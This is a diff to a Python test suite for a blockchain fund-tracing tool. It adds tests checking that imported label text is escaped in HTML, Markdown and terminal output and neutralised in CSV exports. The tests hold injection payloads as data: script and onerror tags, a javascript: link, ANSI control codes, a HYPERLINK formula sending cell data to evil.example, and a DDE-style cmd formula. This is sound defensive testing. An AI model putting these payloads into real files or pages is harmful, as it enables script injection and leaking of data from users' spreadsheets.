@@ -3106,7 +3106,7 @@ try:
           set(doc50["label_evidence"]) == {HOP, BINANCE_COLD} and doc50["label_evidence"][HOP]["weak"],
           str(list(doc50["label_evidence"])))
     check("evidence pack (en): the weak label is marked where it is named and in the provenance list",
-          f"to {HOP} (Fixture | Phish 50, weak source)" in en50 and "## Where the labels come from" in en50
+          f"to {HOP} (Fixture \\| Phish 50, weak source)" in en50 and "## Where the labels come from" in en50
           and "(**weak source**): dataset fixture-weak50" in en50 and "listed by OFAC per fixture-weak50" in en50
           and "dataset known.json" in en50, en50[en50.find("## Where the"):][:600])
     check("evidence pack (ru): the section and the weak marker are in Russian; imported text escaped",
@@ -3117,6 +3117,110 @@ try:
 finally:
     bulk50.DB_PATH, chains.transfers, prices.native_price, drain50.check = real50
     bulk50._reset()
+    labels._KNOWN.clear()
+
+
+# ---------------------------------------------------------------- untrusted label text
+section("51. Imported label text is untrusted: escaped in HTML/Markdown/terminal, neutralised in CSV (task 3.4)")
+import csv as csv51, io as io51, json as json51, pathlib as pathlib51, xml.etree.ElementTree as et51
+from typer.testing import CliRunner as Runner51
+from chainrecon import (report as report51, evidence as ev51, drain as drain51, export as export51,
+                        analysis as an51, investigate as inv51, untrusted, cli as cli51)
+from chainrecon.labels import bulk as bulk51
+dir51 = pathlib51.Path(tempfile.mkdtemp())
+real51 = (bulk51.DB_PATH, chains.transfers, prices.native_price, drain51.check)
+bulk51.DB_PATH = dir51 / "bulk_labels.sqlite"
+bulk51._reset()
+EVIL51 = ('<script>alert(51)</script> [bold]boom[/bold] [click](https://evil.example) '
+          '| x | \x1b[2J`code`')
+FORMULA51 = '=HYPERLINK("https://evil.example/?"&A1,"open")'
+try:
+    bulk51.replace_dataset({"dataset": "fixture-evil51", "title": "evil", "source": "fixture",
+                            "source_kind": "community", "url": "", "licence": "CC0",
+                            "imported_at": "2026-11-19"}, [
+        {"key": HOP, "chain": "btc", "name": EVIL51, "type": "scam", "category": "<img src=x onerror=alert(1)>",
+         "upstream": "javascript:alert(51)", "lastmod": "", "confidence": "web_crawl", "strength": 1,
+         "kind": "attribution", "actor": "", "licence": "CC0", "imported_at": "2026-11-19"}])
+    labels._KNOWN.clear()
+    shown51 = labels.label_of(HOP) or ""
+    check("import strips terminal control codes from label text; markup is kept as data",
+          "\x1b" not in shown51 and "<script>alert(51)</script>" in shown51, repr(shown51))
+
+    chains.transfers, prices.native_price = report_history, (lambda c="eth": None)
+    paths51 = report51.generate(SUBJ, "btc", 3, 3, dir51 / "reports")
+    html51 = paths51["html"].read_text(encoding="utf-8")
+    md51 = paths51["md"].read_text(encoding="utf-8")
+    fence51 = md51[md51.find("## Fund-flow trace"):md51.find("## Methodology")]
+    md51 = md51.replace(fence51, "")        # inside the code block the label is literal text
+    check("case file HTML: label, category and upstream escaped; no script, no javascript: link",
+          "<script>alert(51)" not in html51 and "&lt;script&gt;alert(51)&lt;/script&gt;" in html51
+          and "<img src=x" not in html51 and 'href="javascript:' not in html51
+          and "href='javascript:" not in html51 and "javascript:alert(51)" in html51, "")
+    check("case file Markdown: no raw HTML, link or extra table cell from the label",
+          "<script>" not in md51 and "\\<script\\>alert(51)\\</script\\>" in md51
+          and "[click](https://evil.example)" not in md51 and "\\[click\\](https://evil.example)" in md51
+          and "\\| x \\|" in md51 and "\x1b" not in md51
+          and fence51.count("```") == 2 and "<script>alert(51)" in fence51, md51[md51.find("## Where"):][:400])
+    gm51 = inv51.guidance_markdown({"guidance": {"headline": "h", "warning": "w", "expectation": "e",
+                                                 "steps": [{"title": f"Contact {EVIL51}", "body": "a\nb <c>",
+                                                            "urgent": True}]}})
+    check("guidance Markdown escapes a step title built from a label",
+          "<script>" not in gm51 and "**Contact \\<script\\>" in gm51 and "b \\<c\\>" in gm51, gm51)
+    check("a fenced block cannot be closed by text inside it",
+          untrusted.fence("a\n```\nb").startswith("````\n") and untrusted.fence("x").startswith("```\n"))
+
+    drain51.check = lambda address, chain, limit=1000: {
+        "address": SUBJ, "chain": "btc", "verdict": "drained", "reasons": [], "to": HOP,
+        "to_label": labels.label_of(HOP), "to_type": "scam", "start": T0, "end": T0 + 60, "transfers": 1,
+        "assets": {"BTC": 1.5}, "nfts": 0, "other_wallets_same_hour": 0, "resweeps": 0,
+        "drain_txs": [{"timestamp": T0, "value": 1.5, "symbol": "BTC", "hash": "aa" * 32}],
+        "next": [{"exchange_address": BINANCE_COLD, "exchange": labels.label_of(BINANCE_COLD),
+                  "memo": "<b>51</b>", "value": 1.4, "txs": 1, "symbol": "BTC", "last_ts": T0 + 600,
+                  "hash": "bb" * 32, "from": HOP}]}
+    chains.transfers = lambda *a, **k: []
+    doc51 = ev51.build(SUBJ, "btc")
+    evh51, evm51 = ev51.render_html(doc51, "en"), ev51.render_markdown(doc51, "ru")
+    check("evidence pack HTML and Markdown: label and memo escaped",
+          "<script>" not in evh51 and "<b>51</b>" not in evh51 and "&lt;script&gt;" in evh51
+          and "<script>" not in evm51 and "<b>51" not in evm51 and "\\<script\\>" in evm51
+          and "[click](" not in evm51, "")
+
+    graph51 = {"symbol": "BTC", "direction": "out",
+               "nodes": [{"id": SUBJ, "level": 0, "root": True, "type": "unknown"},
+                         {"id": HOP, "level": 1, "label": FORMULA51, "type": "scam"},
+                         {"id": BINANCE_COLD, "level": 2, "label": "  " + FORMULA51 + "\x00", "type": "exchange"}],
+               "edges": [{"from": SUBJ, "to": HOP, "value": 1.5, "tx": 1, "memo": "+cmd|' /C calc'!A0"},
+                         {"from": HOP, "to": BINANCE_COLD, "value": -1.4, "tx": 1, "memo": EVIL51}]}
+    rows51 = list(csv51.reader(io51.StringIO(export51.to_csv(graph51, "btc"))))
+    check("graph CSV: formula labels and memos get a leading apostrophe (also after spaces); amounts stay numbers",
+          rows51[1][4] == "'" + FORMULA51 and rows51[2][4].startswith("'  =HYPERLINK") and "\x00" not in rows51[2][4]
+          and rows51[1][10].startswith("'+cmd") and rows51[2][6] == "-1.4", str(rows51))
+    gml51 = et51.fromstring(export51.to_graphml(graph51, "btc"))
+    gexf51 = et51.fromstring(export51.to_gexf(graph51, "btc"))
+    ns51 = "{http://graphml.graphdrawing.org/xmlns}"
+    texts51 = [d.text for d in gml51.iter(ns51 + "data")]
+    check("GraphML and GEXF stay well-formed XML with the label text as data",
+          FORMULA51 in texts51 and any(t and "<script>alert(51)</script>" in t for t in texts51)
+          and any(n.get("label") == FORMULA51 for n in gexf51.iter("{http://www.gexf.net/1.2draft}node")), "")
+    an51.export_csv([{"address": HOP, "hop": 1, "value": 1.0, "txs": 1, "label": "@SUM(1+1)*cmd"},
+                     {"address": SUBJ, "hop": 2, "value": 2.0, "txs": 1, "label": "\t=1+1"}],
+                    dir51 / "victims.csv", "btc", "BTC")
+    vrows51 = list(csv51.reader((dir51 / "victims.csv").open(encoding="utf-8")))
+    check("victims CSV (analysis.export_csv) neutralises formula labels",
+          vrows51[1][7] == "'@SUM(1+1)*cmd" and vrows51[2][7].startswith("'"), str(vrows51))
+    webui51 = (pathlib51.Path(cli51.__file__).parent / "web" / "index.html").read_text(encoding="utf-8")
+    check("web UI: the client-side CSV quotes every cell and neutralises formulas after spaces",
+          "/^[\\s]*[=+\\-@\\t\\r\\n]/" in webui51 and "s.replace(/\"/g,'\"\"')" in webui51
+          and "replace(/,/g,';')" not in webui51, "")
+
+    out51 = Runner51().invoke(cli51.app, ["label", HOP]).output
+    why51 = Runner51().invoke(cli51.app, ["labels", "why", HOP]).output
+    check("terminal: `label` and `labels why` print rich markup in a label as text",
+          "[bold]boom[/bold]" in out51 and "[bold]boom[/bold]" in why51 and "\x1b[2J" not in out51 + why51
+          and "javascript:alert(51)" in why51, out51 + why51[:600])
+finally:
+    bulk51.DB_PATH, chains.transfers, prices.native_price, drain51.check = real51
+    bulk51._reset()
     labels._KNOWN.clear()
 
 
